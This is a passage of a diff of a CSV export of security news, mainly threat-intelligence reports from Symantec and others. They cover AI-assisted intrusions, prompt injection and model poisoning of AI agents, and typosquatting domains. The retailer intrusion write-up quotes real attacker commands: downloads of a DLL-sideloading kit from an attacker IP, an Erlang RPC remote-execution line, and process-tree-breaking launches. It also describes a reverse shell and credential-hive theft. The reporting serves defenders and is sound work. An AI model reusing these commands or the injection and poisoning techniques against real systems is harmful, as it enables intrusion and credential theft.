 The messages commonly used 24-hour deletion deadlines and call to actions using prominent “RESTORE MESSAGES” links to drive immediate action. They also referenced Microsoft services like Exchange Online, Outlook, Teams, SharePoint and Copilot.
 
 The body of the messages included fake email conversations positioned to be hidden from the recipient, which appears to be an attempt at mail filtering evasion."
-000a1c6998b0,000a1c6998b0,2026-11-17 11:00 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Broadcom/Symantec Blog,AI Security; Identity Security Posture Management; Vulnerability Management; Endpoint Security,Article,"Attackers Pick the Target, AI Does the Rest: Cyber Predictions for 2027",https://www.security.com/threat-intelligence/cyber-ai-predictions-2027,"We expect more of the same in 2027: encrypting ransomware as the steady baseline, with extortion-only waves arriving whenever an attacker finds a zero-day in widely used software","Key points
-
-Humans will pick the target, but AI will run most of the attack.
-
-AI credentials will become the new cloud keys.
-
-Shadow AI agents will present a new challenge.
-
-Patching alone will not be enough to tackle modern threats.
-
-Ransomware will break another record, with data-theft waves on top.
-
-The line between spies and criminals will keep blurring.
-
-As the AI juggernaut continues to roll on, in 2027 we may reach a point where cyber attackers need to do little more than pick a target and collect the money, information or access at the end. AI agents will increasingly handle reconnaissance, exploitation, credential theft and lateral movement, working at machine pace.
-
-Last year, we predicted that agentic AI would lower the barrier to entry for attackers. Over the past 12 months we have watched that happen, and most of our predictions for 2027 extend what we are already seeing, while one or two go further. As organizations give AI agents standing access to their data, we would not be surprised to see a major breach in which the attacker brought almost no tools of their own, because the victim’s own agents did the work.
-
-Humans will pick the target, but AI will run most of the attack
-
-Until recently, attackers used AI as an assistant, however, increasingly, they are putting it in charge. The “Skynet” agent we reported on in October 2026 wired a large language model (LLM) into the center of an attack tool. The tool had around 74 callable functions covering reconnaissance, exploitation, credential theft and botnet control. Its operators described the unattended setting as “Skynet mode” and authorized it to run up to 100,000 steps without human approval.
-
-This is not yet the norm. Most intrusions still have a human at the keyboard making the important decisions. But the direction is clear, and Google’s threat analysts and others have described the same shift from chat-based assistance to agentic orchestration. An agent does not sleep, does not need to be paid and can run many intrusions at once. An operator who once handled one victim at a time could now supervise agents’ activity on dozens.
-
-While agents deployed in most organizations today still run under constrained scopes or human-in-the-loop approvals, they are vulnerable to prompt injection attacks or indirect tool abuse, which could place them under the control of attackers without them even needing to exploit a vulnerability to send the agent rogue. Prompt injection attacks involve the hackers feeding a malicious prompt directly into a LLM that they have gained access to, while an indirect attack involves hackers hiding their payloads or instructions in data consumed by the LLM – such as software tickets, code reviews or web pages that the LLM has been instructed to read. The attackers are essentially tricking the LLM, no vulnerabilities required.
-
-Model poisoning is another way that attackers can potentially interfere with AI agents’ operations. It involves tampering with the data, fine-tuning samples, or open-source weights that an AI uses to learn, so that the AI develops a deliberate blind spot or backdoor known only to the attacker. Security teams are generally so worried about protecting credentials and endpoints, they may not think about whether the intelligence inside the model itself has been compromised. These attacks are also often difficult to detect as the model appears to be functioning normally, and strange outputs may simply be put down to hallucinations.
-
-In 2027 and beyond we expect the human role in many AI-driven cyber attacks to shrink towards choosing targets and collecting the money. Reconnaissance, exploitation, credential theft and lateral movement will increasingly be handled by agents working at machine pace, which means the gap between first access and damage will keep closing. Low-skilled attackers will benefit most: capabilities that once needed a team of specialists will be available to anyone who can point an agent at a list of targets. For defenders, the quality of attacker tradecraft will matter less than its volume.
-
-Agents will also change what attackers use. Living off the land, where attackers use tools already present on the victim’s network, has been one of the defining tactics of the past decade. The next version may be living off the AI: attackers turning the victim’s own coding assistants and agents, and the permissions they hold, against the organization. Gartner forecast task-specific agents in around 40% of enterprise applications by the end of this year, and every one of them holds standing credentials and access to data. We would not be surprised to see the first major breach in which the attacker brought almost no tooling of their own, because the victim’s agents did the work.
-
-AI credentials will become the new cloud keys
-
-Attackers learned long ago that cloud credentials were worth stealing, and AI credentials are their newest target. Our recent research on the Aoki infostealer found it harvesting credential and session files for Claude, Codex, Cursor, Gemini and other AI coding assistants. Skynet, for its part, scans for exposed AI endpoints and uses them to fund and conceal its operations, leaving the victim to pay for every step.
-
-There is a market for what they steal. Google found that underground prices for AI accounts more than doubled in 2026. Stolen AI access is useful in several ways: free computing power, a way around bans imposed on accounts that have been abused, and a way to strip safety controls from commercial models. Attackers can steal AI access in order to run AI-driven attacks.
-
-In 2027, we expect AI keys to join browser cookies and crypto wallets as a standard target for infostealers, and for the resale of stolen AI access to mature into its own underground business, much as initial access brokers did for network access. Developers will be the main targets. A coding assistant’s configuration files can tie together API keys, source code repositories and cloud accounts, which makes a developer’s workstation one of the most valuable machines in the organization. Many victims will discover the theft through an unexpected bill, not an alert.
-
-AI providers will respond with shorter-lived tokens and tighter controls, as the cloud providers did. Attackers will respond by stealing live sessions instead of static keys. If the history of cloud credentials is a guide, it will take organizations a couple of painful years to treat AI credentials with the same care as the rest.
-
-Shadow AI agents will present a new challenge
-
-As the use of AI continues to become more commonplace across almost all organizations and workplaces, we may see a shift from the traditional issue of “shadow IT” where software, hardware, or other services are used without the knowledge or approval of the enterprise’s IT department, to “agent shadow IT”, where AI tools are being used without the knowledge or approval of organizations’ IT or security departments.
-
-This could be employees using things like AI tools, local models, or unapproved plugins to get their work done faster, without telling their IT or security departments. This is likely to become a bigger issue and has been observed already today where security teams cannot protect what they do not know exists. These unofficial AI helpers often have direct access to company data and code, which may get fed back to whoever is running the AI without restrictions or specialized agreements being in place instructing the AI not to leverage or use the data, leading to this becoming a leak or information disclosure issue.
-
-This could also be a more pronounced issue in markets where the popular, Western AI coding assistants are not legitimately available, leading to those wanting to use them turning to rogue operators. A recent Symantec Threat Hunter Team blog discussed how a grey market relay service was installing the genuine OpenAI Codex and Anthropic Claude Code CLIs on enterprise systems and then reconfiguring them to route every request through third-party infrastructure instead of the vendors' own servers. This activity was mostly impacting a variety of enterprises across mainland China where many Western AI coding assistants are not officially available.
-
-Of note was that this operation also disabled the CLI's execution sandbox entirely, enabling network access for the write sandbox, replacing the user's real API credentials with relay-issued tokens, and disabling telemetry and error reporting. While there was no evidence found in this case that the relay operator had abused their level of access, a potential risk is that the configuration it installed would let the operator read every prompt, file, and secret passed through the agent and run commands with the user's full privileges. Given this was not a legitimate service, it’s unlikely any IT or security oversight for this product existed in the organizations where it was being used.
-
-Patching alone will not be enough to tackle modern threats
-
-The PHP2Shell vulnerabilities (CVE-2026-109618 and CVE-2026-109619) show how short the patching window has become. Both flaws allow unauthenticated remote code execution. Technical details leaked on October 20, 2026, a day before the PHP project released fixes, and public proof-of-concept code followed. Attackers did not need to be clever. They just needed to be early.
-
-Defenders are told to patch faster, but patching is a race against machines that defenders cannot win. Testing and deploying a critical patch takes days or weeks, and for some systems, like those older PHP versions, it never happens. AI is shrinking the patching window. It can increasingly read a patch, compare it with the old code and produce a working exploit in minutes, and it can scan open-source projects for flaws before the fixes ship.
-
-Vulnerabilities are also only part of the problem. Attackers using AI are just as good at finding what has no CVE: misconfigurations, forgotten internet-facing systems, default or reused credentials and over-permissioned identities, and at chaining several low-severity weaknesses into a working attack path. In 2027 we expect more breaches in which no single vulnerability was to blame.
-
-So, we expect the conversation to shift from how fast organizations patch to how fast they can make a threat irrelevant, whether or not a patch exists. Think of it as mean time to mitigate. The answer will lean on controls that do not depend on knowing the vulnerability: behavioral blocking, default-deny application control, tight segmentation and identity protections that stop an attacker using what they have stolen. Patching will still matter. It just may not be enough.
-
-Ransomware will break another record, with data-theft waves on top
-
-Ransomware shows no sign of slowing. There were 3,126 claimed attacks in the third quarter of 2026, the highest quarterly total we have recorded, including the busiest single month, August, with 1,184. Across the first three quarters of 2026 there were 7,777 claimed attacks, 28% more than in the same period of 2025 and already close to the 8,498 recorded in the whole of last year.
-
-The line-up behind those numbers keeps changing. Over the past 12 months, Qilin has been the busiest operation with 1,457 claimed attacks, followed by The Gentlemen with 870, a group that did not feature in our 2025 top 10. Akira (604), Inc (482) and DragonForce (391) follow behind. LockBit, which had struggled to rebuild after the disruption of its operation in 2024, is back with 365.
-
-Data-theft-only extortion is less predictable. It surged in 2025, driven by a handful of mass campaigns, notably Cl0p’s attacks on Oracle E-Business Suite and the Salesforce-related attacks carried out by ShinyHunters, and it fell back in 2026, with 808 identified extortion-only attacks in the first three-quarters of 2026, against 1,187 a year earlier. One campaign against a vulnerability in a widely used enterprise product can add hundreds of victims of these kinds of attacks in a single quarter, making the likely volume of these kinds of attacks harder to predict.
-
-We expect more of the same in 2027: encrypting ransomware as the steady baseline, with extortion-only waves arriving whenever an attacker finds a zero-day in widely used software. Encryption may keep its place partly because it pays better: Coveware found victims paid in only around 15% of cases in the second quarter of 2026 where leaking data was the only threat.
-
-The line between spies and criminals will keep blurring
-
-Many of the threat actors we track no longer fit neatly into a single category. Our research on Jewelbug found a China-based group running espionage operations and a cryptocurrency fraud business from the same infrastructure and the same control panel. On one side it compromised government webmail in the Middle East. On the other, it ran an AI-generated network of fake exchange download pages to target Chinese-speaking crypto users. We assess that the fraud business most likely supplied access, infrastructure and delivery for the espionage.
-
-Warlock, a ransomware operation we wrote about in our Ransomware 2026 whitepaper and blogged about more recently in October 2026, fits the pattern too. Some of its tools trace back to earlier Chinese espionage activity, and ransomware may at times serve to obscure espionage.
-
-We expect this to go further in 2027. Governments that want deniable capabilities have every incentive to let contractors fund themselves through e-crime, and criminals gain tooling, protection or simply tolerance in return. The result is groups whose motives change from one intrusion to the next: espionage on Monday, extortion on Friday.
-
-We expect to see more high-profile incidents in which ransomware turns out to have been a cover for espionage or sabotage, and incident responders will have to start asking what the ransomware was hiding. Attribution will get harder, and the stakes will rise with it. Defenders may need to stop running separate playbooks for ransomware and espionage. Every ransomware incident should include a search for earlier access and for what was taken before anything was encrypted.
-
-What to do about it?
-
-Several of the trends above share one answer: reduce what attackers can do once they are on a network. Behavioral protection, visibility across endpoints and cloud, and governing how AI is used inside your organization matter more than ever when exploits arrive faster than patches. For resource-strapped teams or complex enterprises looking to deepen visibility and correlate signals across their stack, solutions such as Symantec CBX can fill that gap.
-
-Learn more in our predictions webinar
-
-Catch a live breakdown of what’s ahead in our 2027 Threat Predictions webinar with Principal Intelligence Analyst Dick O'Brien and Threat Analyst Alan Neville on December 16, 2026. Register now to gain expert insights into the key AI, ransomware, and espionage trends to plan for in 2027."
 5ce47669ab03,5ce47669ab03,2026-11-17 09:30 UTC,"Attacks, Breaches & Threat Intel",,Infosecurity Magazine,AI Security; Threat Intelligence; Vulnerability Management,Article,"Fully Autonomous Agentic Attacks Are Three Months Away, Google Warns",https://www.infosecurity-magazine.com/news/fully-autonomous-agentic-attacks/,"” Attacks Are Easy to Spot GTIG said the “low barrier to entry, ease of integrating new exploits and massive scaling potential” is going to make such frameworks an enduringly...","Google expects sophisticated, fully autonomous agentic attacks to emerge in the next three to six months after observing a “paradigm shift” in the use of pen-testing frameworks like ARTEX in the past quarter.
 
 The tech giant’s Google Threat Intelligence Group (GTIG) shared the news in its latest quarterly GTIG AI Threat Tracker published on November 16.
@@ -28951,67 +28708,6 @@ Figure 6: APIMart advertised prices
 
 Threat Actors Continue Using AI for Productivity Gains
  [truncated for CSV - full text is in the JSON export]"
-6eb5edcd7238,6eb5edcd7238,2026-11-16 11:00 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Broadcom/Symantec Blog,Code Security; Threat Intelligence,Article,Typosquatters Copy Big Brands’ New Domains Within a Day of Registration,https://www.security.com/threat-intelligence/typosquatting-new-brand-domains,Only two pairs did anything else,"The name changes were small. Classic typosquatting techniques such as keyboard-adjacent swaps, homoglyphs or hyphen insertion were absent. Instead, the actors favored edits that kept the name readable and plausible, which a hurried reader would be unlikely to notice.
-
-Of the 27 pairs, 15 dropped a plural or possessive “s” (fyzadasavings became fyzadasaving), six left out a single letter (greystarbenefits became greystarbenfits) and four collapsed a double letter (mywayconnect became mywayconect). That makes 25 plain deletions. Only two pairs did anything else. One added a letter (tradealgotcpasettlement became tradealgotcpassettlement) and one swapped a vowel (yourmsdbenefits became yourmsdbenifits).
-
-The dropped plural “s” was the most common edit. Savings became saving, claims became claim and sweeps became sweep. People often say and type the singular form, which may make these the most effective typos. The actors also folded novelty top-level domains (TLDs) back into .com, likely because users default to it; carmax[.]claims became carmaxclaim[.]com and mcdonaldsmedia[.]network became mcdonaldmedianetwork[.]com. A single lookalike could also shadow several authentic domains. For example, carmaxclaim[.]com covered both carmax[.]claims and carmaxclaims[.]com, while yourmsdbenefits[.]com drew three separate variants from two registrars.
-
-Monetization
-
-When queried, the lookalikes served one of three kinds of content. Some were parked placeholder pages that earned money from pay-per-click advertising feeds. Others were deceptive search portals whose results led to scam blogs, or brand-themed blogs written around the typosquatted name and packed with ads that routed visitors to scam sites.
-
-This low-grade scam traffic may not be the end goal. Advertising networks of this kind can also be abused for malvertising and credential harvesting, and a domain that serves ads today could serve a fake claims form tomorrow with a single Domain Name System (DNS) or content change. Visitors who reach these domains are already primed to enter personal details. Symantec continues to track the campaign’s scope and persistence.
-
-Protection
-
-WebPulse, the collaborative intelligence cloud behind Symantec web security, placed the identified domains in security categories and can catch new variants through shared detection patterns.
-
-For more information on Symantec protection against this campaign, see the Protection Bulletin.
-
-Indicators of Compromise
-
-ontherockrebate[.]com
-
-mypgsweep[.]com
-
-asrelbisaving[.]com
-
-fyzadasaving[.]com
-
-ijornisavings[.]com
-
-healthspringproducer[.]com
-
-arlocareheath[.]com
-
-hithebeamsweeps[.]com
-
-mywayconect[.]com
-
-sunharbosaving[.]com
-
-getpgsoffer[.]com
-
-celmodpharmacy[.]com
-
-mcdonaldmedianetwork[.]com
-
-aveirwirless[.]com
-
-insulinsavingprogram[.]com
-
-ukvaluestudy[.]com
-
-greystarbenfits[.]com
-
-carmaxclaim[.]com
-
-kmxclaim[.]com
-
-aildatasettlment[.]com
-
-tradealgotcpassettlement[.]com"
 a1248846268b,a1248846268b,2026-11-16 09:55 UTC,"Attacks, Breaches & Threat Intel",ESET,ESET WeLiveSecurity,Data Security Posture Management; Identity Security Posture Management; Email and Collaboration Security,Article,Is it safe to upload my passport or ID online?,https://www.welivesecurity.com/en/privacy/is-it-safe-upload-passport-id-online/,Identity is the foundation of trust in our digital world,"Identity is the foundation of trust in our digital world. It’s how banks, governments, and website owners prove who you say you are. As online laws tighten around the globe and fraud worsens, there’s an ever-greater chance you’ll be asked to provide important identification documents like passports as proof of ID.
 
 But how do you know that information will be properly protected? And what are the risks if something goes wrong? This isn’t theoretical. In May 2026, third-party site the UK Visa Portal exposed at least 100,000 passports and selfies belonging to users.
@@ -32281,7 +31977,6 @@ Critical
 Datastore wipe artifacts
 
 Rapid creation of wipe markers or destructiv [truncated for CSV - full text is in the JSON export]"
-3ee7e7607636,3ee7e7607636,2026-11-13 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,The Real Cost of Cybersecurity Is Not the Attack,https://news.google.com/rss/articles/CBMiiAFBVV95cUxQWDJlcGcyemdZZGQ1YXNFdE5tQjNqeWhuMXJ3a2dqR05NWkwyS2I0STBFaTRaMHpVMHp4aF82WlgzV3lOS3FUQVV0NXZrOEFfclJ6SW45R19YX3I5cG1oX1dqcXhGaFh3cS1tWGlfWW5qVUJEcHlXbGtleFBzR1VZaldkSE9JbjBB?oc=5,,
 e63bcad72baf,24df361d8ba0,2026-11-12 19:00 UTC,"Attacks, Breaches & Threat Intel",Cisco Security,Talos Intelligence,Vulnerability Management,Article,Never be afraid to ask questions,https://blog.talosintelligence.com/never-be-afraid-to-ask-questions/,"Start by addressing the actively exploited Outlook vulnerability (CVE-2026-124194), the Google Chrome vulnerability, and the critical RCEs in externally facing or core services...","Welcome to this week's edition of the Threat Source newsletter.
 
 Back in college, I took an anthropology course called “Peoples and Cultures of Southeast Asia.” While the title sounded like your everyday anthro course, this one was a little different. It had fewer students, maybe around 10, and took place from 7 – 9 p.m., most college kids’ nightmare — but it was the perfect time of day to videochat with Malaysian students on the other side of the globe with a 12-hour time difference.
@@ -33460,281 +33155,6 @@ Explore All Posts by Aaron Linskens
 Tags
 
 artifact repository repository software bill of materials dependencies Nexus Repository Open Source repository management Nexus Repository Pro software infrastructure Sonatype Nexus Repository"
-ccc88de1507e,ccc88de1507e,2026-11-12 11:00 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Broadcom/Symantec Blog,AI Security; Server & Workload Protection; Endpoint Security; Threat Intelligence,Article,How AI Revived a Stalled Attack on a U.S. Retailer,https://www.security.com/threat-intelligence/ai-assisted-attack-us-retailer,"Similar labelled scripts also appeared on September 18, 2026 on three database servers in the same network, so the web server was not the first place the attackers appeared to...","How the attackers used AI
-
-Phase one: hand-typed commands
-
-Activity on the web server began on September 21, 2026, with a short burst of discovery commands, followed by a gap of about 12 hours. When it resumed on September 22, the commands showed the marks of manual typing. Across 110 distinct actions there were three typing errors (including systemifo and pwoershell), each corrected within seconds, and the command lengths averaged about 45 characters. The attackers re-ran the same blocked loader five times in about 20 minutes with no change of approach.
-
-Phase two: AI-generated commands
-
-On September 23, the attackers executed around 50 long scripts over roughly two hours. The median script ran to more than 500 characters, over 10 times the length of the hand-typed commands. None of the scripts contained a typing error. Each submission bundled several probes, labelled each result with a banner such as ===FILES MENTIONING CONN STRINGS===, wrapped cmdlets in error handling and capped the amount of output returned. That layout suits a consumer reading results back through a narrow text channel, and it is a common pattern in code generated by large language models (LLMs).
-
-The strongest evidence of AI usage was in the comments. Several scripts opened with text that stated a hypothesis, cited earlier results and revised a previous conclusion before acting. One recorded that earlier negative results about a server had come from a SOCKS proxy channel known to report false successes, so the conclusion had to be re-measured from a host with a direct route. Human operators do not usually write that kind of deliberation into a one-shot web shell command.
-
-An operator in the loop, not an autonomous agent
-
-The gap between submissions never fell below seven seconds and longer pauses of two-to-eight minutes came before changes of strategy. There was no scanner-style burst activity and no fixed-interval beaconing. This is consistent with an operator copying output into an AI tool and pasting the next command into the web shell. Symantec assesses the AI assistance with high confidence and the operator-in-the-loop model with moderate confidence. The model or service involved could not be identified.
-
-Similar labelled scripts also appeared on September 18, 2026 on three database servers in the same network, so the web server was not the first place the attackers appeared to use AI. Comments disappeared from the data between September 19 and 22 and returned in a different style, which may mean that more than one AI model was in use.
-
-Tooling and tradecraft
-
-DLL sideloading
-
-The attackers downloaded an old, legitimate Bitdefender executable (bdreinit.exe) with a malicious DLL (log.dll) and a file named log.txt. The executable loads log.dll from its own folder, and the DLL reads and decrypts the text file, which holds the payload. The pairing has been documented in public reporting by Elastic and SecureWorks (now part of Sophos) on ShadowPad loaders. However, the bdreinit.exe and log.dll pairing has also been used by several threat actors in different operations, so it does not on its own identify the malware or the actor. A second set used a G DATA signed executable (ask.exe) with ask.dll and ask.txt.
-
-ShadowPad is a modular remote access Trojan (RAT) that is closely associated with China-based APT groups. It is associated with various threat groups, particularly the APT41-nexus groups such as Blackfly, Grayfly and Redfly. It was documented being used by Glowworm in 2024, which was the first time that group had been observed using the malware. It has more recently been used in attacks where ransomware has been deployed. Typically, ShadowPad is loaded onto victim networks via DLL sideloading. DLL sideloading is a technique where the attackers use the DLL search order mechanism in Windows to plant and then invoke a legitimate application that executes a malicious DLL payload.
-
-Process-tree breaking
-
-After repeated terminations, the attackers deployed a utility called BreakChain, which relaunches a target so that it no longer appears as a child of the IIS worker process (w3wp.exe). It offers five launch modes and the attackers used two, the WMI and shell modes. About 75 minutes after the first build was blocked, the attackers deployed a second build.
-
-Yuze tunnelling tool
-
-In the August 2026 intrusion at a different organization, the attackers ran Yuze to connect back to 204.194.49[.]129, the same server later used to stage payloads against the retailer. Yuze is a lightweight, open-source tunnelling tool that supports forward and reverse SOCKS5 proxies. Trend Micro has documented its use by Warlock ransomware attackers, and Warlock is developed by a China-nexus actor Symantec tracks as Longlegs (aka Storm-2603). Because Yuze is publicly available, its presence is not enough on its own to tie this activity to Warlock or Longlegs.
-
-Attack chain: Intrusion against a U.S. retail organization
-
-The initial infection vector is unknown. The earliest malicious activity took place on September 18, 2026, on three servers within the same organization (Computer 1, Computer 2 and Computer 3), all running Microsoft SQL Server. On each, malicious commands were launched as cmd.exe running directly under sqlservr.exe, which indicates that they were issued through the database service itself, most likely via its xp_cmdshell feature.
-
-On Computer 2, the commands arrived as multi-part PowerShell scripts in which each section was introduced by a quoted text label, so that a single execution returned a structured report. This layout, together with the very short gaps between submissions, resembles output generated by an LLM rather than commands typed by hand, and it recurs throughout the intrusion.
-
-""### whoami/priv ###""whoami /priv""### cmdkey ###""cmdkey /list""### RMS service accounts ###""Get-CimInstance Win32_Service | Where-Object {$_.PathName -match 'RMS|Store|Dynamics'} | Select-Object Name,StartName,PathName | Format-List | Out-String
-
-Further scripts searched the point-of-sale synchronization directories for files containing credentials or connection strings. That the attackers went straight to these folders suggests that they had already identified the retail application. The scripts also tested whether the server could reach the internet by opening a TCP connection to 155.254.22[.]215 on port 9458. The attackers repeated this egress test on Computer 1 shortly afterwards.
-
-The attackers then built a privilege escalation tool directly on Computer 2. Around 20 consecutive PowerShell commands appended base64-encoded text to a file in a new folder under ProgramData, which was decoded with Certutil and compiled with the .NET C# compiler, csc.exe. The source was EfsPotato, a publicly available exploit that abuses the Windows Encrypting File System RPC interface to run commands as SYSTEM. The payload saved the SAM, SYSTEM and SECURITY registry hives, from which an attacker can extract local NTLM password hashes, cached domain credentials and LSA secrets.
-
-On September 21 a fourth computer (Computer 4), a Windows web server, appeared. Its malicious commands were launched as cmd.exe under w3wp.exe, which is characteristic of a compromised web application. A short burst of discovery was followed by a gap of about 12 hours.
-
-When activity resumed on September 22, the commands showed signs of typing by a person, including the mistyped “systemifo” and “pwoershell,”. The attackers used Invoke-WebRequest to pull bdreinit.exe, log.dll and log.txt from 204.194.49[.]129 on port 8080 into the ProgramData folder:
-
-powershell invoke-webrequest 204.194.49.129:8080/log.txt -OutFile CSIDL_COMMON_APPDATA\log.txtpowershell invoke-webrequest 204.194.49.129:8080/log.dll -OutFile CSIDL_COMMON_APPDATA\log.dllpowershell invoke-webrequest 204.194.49.129:8080/bdreinit.exe -OutFile CSIDL_COMMON_APPDATA\bdreinit.exe
-
-Security terminated bdreinit.exe each time, but the attackers launched it roughly five times in less than 20 minutes, directly, through cmd.exe and through PowerShell. They then downloaded a PowerShell script, server.ps1, first from 166.0.25[.]106 and then from 154.81.37[.]136, which indicates fallback infrastructure. The script was an AES-encrypted PowerShell reverse shell that connects back to 166.0.25[.]106 on port 443. For persistent access that did not depend on the original entry point, the attackers also wrote two ASP web shells (filemanager.asp and qwdajhsd.asp) into the web application's images folder.
-
-On September 23 the attackers returned to Computer 4, deleted the earlier files and staged a second side-loading set, ask.exe, ask.dll and ask.txt, launched with a -gdata argument. They also used an executable named mmc.exe, a name that mimics the Microsoft Management Console, as an intermediary to launch the others, presumably to change the parent process. After the launches were again terminated, they deleted the files and downloaded them once more. They then fetched a utility named BreakChainC.exe.
-
-Shortly afterwards, the commands changed character again. For nearly two hours they were long, multi-part PowerShell scripts, often only seconds apart, with no typing errors, and labelled sections such as: ===FILES MENTIONING CONN STRINGS===. Each appeared to build on the output of the one before it. The attackers collected credentials from the web server, including: connection strings; the FileZilla Server user database; FileZilla, WinSCP and PuTTY client settings; saved RDP files; IIS configuration, and Windows logon registry values.
-
-The attackers then turned to the server's monitoring software. They located the SolarWinds Orion installation, queried its local SQL Server instance for the table of monitored nodes, and read the Zabbix agent's pre-shared key. Using SQL logins and passwords that they already held, they connected to two remote SQL Servers and tested whether each login had the sysadmin role.
-
-The next step was lateral movement. The attackers identified the RabbitMQ message broker that ships with Orion and read its Erlang cookie file (.erlang.cookie): the shared secret that Erlang nodes use to authenticate to one another. They ran the erl.exe that Orion bundles, with the cookie, to call the RabbitMQ node on a second web server and run an operating system command. About 10 minutes had passed since they first queried the Orion service. The command was encoded as a list of decimal character codes, which does not appear in plain text in the command line:
-
-""CSIDL_PROGRAM_FILESX86\solarwinds\orion\erlang\erts-9.0\bin\erl.exe"" -noshell -sname <random> -setcookie [REMOVED] -eval ""io:put_chars(rpc:call('rabbit@<web server 2>',os,cmd,[[119,104,111,97,109,105]])),halt().""
-
-The first command decodes to whoami. Subsequent calls decode to registry queries against the SAM database, the SECURITY hive's cached-logon and LSA secrets locations, and the built-in Administrator account, which together hold password hashes, cached domain credentials and LSA secrets.
-
-Several of the scripts that followed opened with comments that stated a hypothesis, cited earlier results and revised a previous conclusion. This is unusual in commands and suggests that the reasoning of the tool generating them was being passed through with the code. The comments also refer to a SOCKS channel that the attackers were already using to reach the internal network; the telemetry does not show it being set up.
-
-# Re-measure <host A> from <host B>, which shares the /27 with it.# Every previous negative result about <host A> came from our SOCKS channel, and that# channel is known to fabricate success on <host A> (445/139) - and to 401 even with# valid SSPI. So the ""FTP anonymous off, 9 reused passwords failed"" verdict has# to be re-taken from a vantage point that actually routes to the host.
-
-Later that same day, the attackers fetched a second build of the process-tree-breaking utility, BreakChainCs.exe, and used its shell and WMI modes to launch bdreinit.exe and the ask.exe kit so that they no longer appeared as children of w3wp.exe. They also copied ask.exe to a file named w3wp.exe in ProgramData, matching the name of the IIS worker process.
-
-CSIDL_COMMON_APPDATA\breakchaincs.exe -m wmi ""CSIDL_COMMON_APPDATA\bdreinit.exe""cmd /c copy CSIDL_COMMON_APPDATA\ask.exe CSIDL_COMMON_APPDATA\w3wp.exe
-
-On September 24, a fifth computer (Computer 5), another SQL Server host, saved its SAM and SECURITY hives to a new folder under ProgramData. Activity resumed on a larger scale on September 25. On Computer 4, the security product detected a Chisel tunnelling tool, and the attackers ran a PowerShell download cradle to fetch a script, sqlrun2.ps1, from a new staging server at 108.165.20[.]205 on port 8080.
-
-Computer 2 was active again the same day, and its commands suggest that it is a domain controller. The attackers saved the registry hives again, searched the system drive for NTDS.dit, the Active Directory database that stores the password hashes for every domain account, and searched SYSVOL for Group Policy Preferences cpassword values and Active Directory for LAPS (Local Administrator Password Solution) passwords. They also tried a short list of candidate passwords for the sa account against several SQL Servers, and xp_cmdshell commands then ran against one of them, which indicates that one login succeeded.
-
-A sixth computer (Computer 6) joined the activity that afternoon, and the attackers scanned more than a dozen internal hosts for SQL Server, SMB, RDP and WinRM ports. On September 26 a seventh computer (Computer 7), running an older version of SQL Server, ran a password sprayer. It downloaded a list of credential pairs from the new staging server and tested each pair against a web service. Several file names in this incident begin with i followed by a number, such as i187_winspray.ps1, which may be a per-target numbering scheme in the attackers' tooling. Use of the sprayer on this computer continued until at least September 29.
-
-Significance
-
-The most important finding in this investigation is not a new technique. Erlang remote procedure calls, cookie theft and credential harvesting from configuration files are all long documented. What AI assistance appears to have changed is the speed and reliability with which the attackers applied them. Within about 10 minutes of discovering what software ran on the web server, the operators had identified an unfamiliar message broker, located its shared secret and used it to run commands on another host. The day before, the same operators with the same access had achieved little.
-
-The tooling suggests that AI was added to an existing toolkit rather than being its source. The same side-loading components and staging server appeared in an earlier intrusion in which Symantec found no signs of AI assistance. A separate report published on September 22, 2026 by Gambit Security described a financially motivated operator who ran open-source AI tools against online retailers, whose AI console loaded a Chinese-language persona titled “SOUL - Red Team Operator,” and listed 155.254.22[.]215 as its staging and command server and AI console. That is the address the attackers tested from the victim's servers on September 18, 2026. Taken together, the shared address, the focus on retailers, and the search for point-of-sale credentials suggest that the two operations may be linked, although the Gambit report does not mention the loaders described here. It does describe an instruction to wipe card data after extraction, but we saw no destructive activity in this intrusion.
-
-Other AI-assisted attacks
-
-This attack was one of dozens of AI-assisted attacks Threat Hunter has investigated in recent months. Several further cases remain under investigation.
-
-The pace of these attacks increased as the quarter went on, with the majority of attacks occurring in September. Brief outlines of some of these attacks are below.
-
-University web server in Vietnam
-
-In June 2026, attackers deployed a web shell on a university web server in Vietnam and altered the site's configuration so that a malicious component would load with it. They also overwrote some of its core files and changed file dates to cover their tracks. They next made six failed attempts to download PrintSpoofer, a public tool that gives attackers full control of a Windows machine. When direct downloads failed, they smuggled the tool in as text and rebuilt it on the server.
-
-The aim of the attack seems to have been to take full control of the server and keep that access. Attacker commands ran about a second apart, and the first sessions were separated by almost exactly three and 12 hours, which points to automation. One of the clearest signs of AI usage was a script that contained numbered notes in Chinese addressed to the operator, including a suggestion to focus on a particular directory because of a username found earlier. That read like a chat assistant's reply pasted straight into the attack.
-
-ICT provider in East Africa
-
-In late August 2026, attackers spent about 61 hours inside the network of a technology provider that serves banks and telecoms in East Africa. They ran commands through both a web shell and the company's database service, set up tunnels to route their traffic, prepared a dump of stored login credentials in a web folder and used a built-in Windows tool to copy the Active Directory database, which holds password hashes for every account. They also searched files for mobile-money terms, such as M-Pesa, and for payment keys and callback addresses. This suggests they were after the credentials that connect the company's systems to mobile payment services.
-
-For one period, the nature of the attacker commands changed in the same way as described above in our account of the attack on the U.S. retail organization. The attackers submitted 212 long scripts, averaging about 1,000 characters, with explanatory comments, tidy labelled output and no typing errors. One script built a list of likely passwords from the names of the company's applications, which it had found earlier, and another built a low-level network query by hand that worked the first time. In the later hands-on phases, five commands in a row failed with simple mistakes. The AI added no new technique, but it let the attackers apply known ones quickly and accurately.
-
-Government hydroelectric company in a south Asian country
-
-In August 2026, attackers deployed a PHP web shell on a Windows server belonging to a hydroelectric power company in a south Asian country. After some hand-typed reconnaissance on August 13, they switched to PowerShell scripts that tried four sets of credentials against several databases, pulled rows from tables that held passwords, checked whether the account had administrator rights (using obfuscated queries) and whether it could run commands through the database, and then tried to run a command on a second server.
-
-The goal appears to have been to harvest passwords and move laterally to other systems. The scripts had section headings, neat error reports and trimmed output, which is typical of AI-written code. One still contained the placeholder YOUR_IP where an attacker's server address should have been, which suggests the generated script was pasted in without being edited.
-
-Web hosting server in a south Asian country
-
-In July 2026, attackers used a web shell on a shared web hosting server in a south Asian country. They worked in four bursts about three hours apart, running roughly 970 commands about one second apart with no typing errors, which points to automated or AI-driven activity.
-
